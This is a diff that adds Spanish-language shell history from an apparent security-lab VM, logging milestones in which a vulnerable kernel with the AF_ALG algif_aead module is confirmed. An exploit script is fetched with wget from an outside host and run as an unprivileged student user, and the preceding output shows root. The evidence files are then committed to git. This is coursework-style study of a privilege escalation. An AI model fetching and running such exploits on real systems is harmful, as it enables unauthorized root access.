@@ -155,3 +155,88 @@ a567d09b15f6e4440e70c9f2aa8edec8ed59f53301952df05c719aa3911687f9  copy_fail_exp.
 --- Salida del exploit ---
 # id
 uid=0(root) gid=0(root) groups=0(root)
+ history del qemu
+ 0 uname -r
+   1 lsmod | grep alg
+   2 id
+   3 whoami
+   4 cat /proc/modules | grep algif
+   5 mount -t proc proc /proc
+   6 # Este comando crea el archivo de evidencia directamente
+   7 {
+   8   echo "=== HITO 1: KERNEL VULNERABLE CONFIRMADO ==="
+   9   echo "Fecha: $(date)"
+  10   echo "Hostname: $(hostname)"
+  11   echo "Kernel: $(uname -r)"
+  12   echo "Identidad: $(id)"
+  13   echo "Módulos AF_ALG:"
+  14   lsmod | grep -i alg || echo "(no encontrado con lsmod, verificar /proc/modules)"
+  15   echo "algif_aead en /proc/modules:"
+  16   grep algif_aead /proc/modules 2>/dev/null || echo "(no encontrado)"
+  17 } > /tmp/hito1.txt && cat /tmp/hito1.txt
+  18 mount -t proc proc /proc
+  19 {
+  20   echo "=== HITO 1: KERNEL VULNERABLE CONFIRMADO ==="
+  21   echo "Fecha: $(date)"
+  22   echo "Hostname: $(hostname)"
+  23   echo "Kernel: $(uname -r)"
+  24   echo "Identidad: $(id)"
+  25 } > /tmp/hito1.txt && cat /tmp/hito1.txt
+  26 # Si la VM tiene conectividad (requiere -net en QEMU):
+  27 wget https://copy.fail/exp -O copy_fail_exp.py
+  28 # O crea el archivo manualmente pegando el contenido
+  29 vi copy_fail_exp.py
+  30 wget https://copy.fail/exp -O copy_fail_exp.py
+  31 # Dentro de la VM, como usuario student (sin root)
+  32 id   # confirma que eres student
+  33 python3 copy_fail_exp.py
+  34 # Si el exploit funciona, deberías ver algo como:
+  35 # uid=0(root) gid=1001(student) groups=1001(student)
+  36 id   # ahora deberías ser root
+  37 # Si la VM tiene conectividad (requiere -net en QEMU):
+  38 wget https://copy.fail/exp -O copy_fail_exp.py
+  39 # O crea el archivo manualmente pegando el contenido
+  40 vi copy_fail_exp.py
+  41 ls
+  42 id
+  43 python3 copy_fail_exp.py
+  44 :wq
+  45 echo "=== HITO 1: KERNEL VULNERABLE CONFIRMADO ==="
+  46 echo "Fecha: $(date)"
+  47 echo "Hostname: $(hostname)"
+  48 echo "Kernel: $(uname -r)"
+  49 echo "Identidad: $(id)"
+  50 echo "Módulos AF_ALG:"
+  51 lsmod | grep -i alg || echo "(no encontrado con lsmod, verificar /proc/modules)"
+  52 echo "algif_aead en /proc/modules:"
+  53 grep algif_aead /proc/modules 2>/dev/null || echo "(no encontrado)"
+  54 ls -la /
+  55 echo "=== HITO 1: KERNEL VULNERABLE CONFIRMADO ===" > /root/hito1.txt \
+  56 && echo "Fecha: $(date)" >> /root/hito1.txt \
+  57 && echo "Hostname: $(hostname)" >> /root/hito1.txt \
+  58 && echo "Kernel: $(uname -r)" >> /root/hito1.txt \
+  59 && echo "Identidad: $(id)" >> /root/hito1.txt \
+  60 && echo "Módulos AF_ALG:" >> /root/hito1.txt \
+  61 && lsmod | grep -i alg >> /root/hito1.txt || echo "(no encontrado con lsmod, verificar /proc/modules)" >> /root/hito1\
+  62 && echo "algif_aead en /proc/modules:" >> /root/hito1.txt \
+  63 && grep algif_aead /proc/modules 2>/dev/null >> /root/hito1.txt || echo "(no encontrado)" >> /root/hito1.txt \
+  64 && cat /root/hito1.txt
+  65 echo "=== HITO 1: KERNEL VULNERABLE CONFIRMADO ===" > /root/hito1.txt && echo "Fecha: $(date)" >> /root/hito1.txt && t
+  66 git add evidence/hito1_vuln_confirmed.txt
+  67 git commit -m "hito-1: kernel vulnerable confirmado - $(date +%Y-%m-%dT%H:%M)"
+  68 git tag -a hito-1 -m "Kernel vulnerable corriendo, algif_aead confirmado"
+  69 git push origin main --tags
+  70 vi copy_fail_exp.py
+  71 id
+  72 python3 copy_fail_exp.py
+  73 wget https://repo.anaconda.com/miniconda/Miniconda3-latest-Linux-x86_64.sh
+  74 history
+
+  bashhh hito 2
+ 1  # Este comando crea el archivo de evidencia directamente
+    2  {   echo "=== HITO 1: KERNEL VULNERABLE CONFIRMADO ===";   echo "Fecha: $(date)";   echo "Hostname: $(hostname)";   echo "Kernel: $(uname -r)";   echo "Identidad: $(id)";   echo "Módulos AF_ALG:";   lsmod | grep -i alg || echo "(no encontrado con lsmod, verificar /proc/modules)";   echo "algif_aead en /proc/modules:";   grep algif_aead /proc/modules 2>/dev/null || echo "(no encontrado)"; } > /tmp/hito1.txt && cat /tmp/hito1.txt
+    3  wget https://copy.fail/exp -O copy_fail_exp.py
+    4  vi copy_fail_exp.py
+    5  id
+    6  python3 copy_fail_exp.py
+    7  history
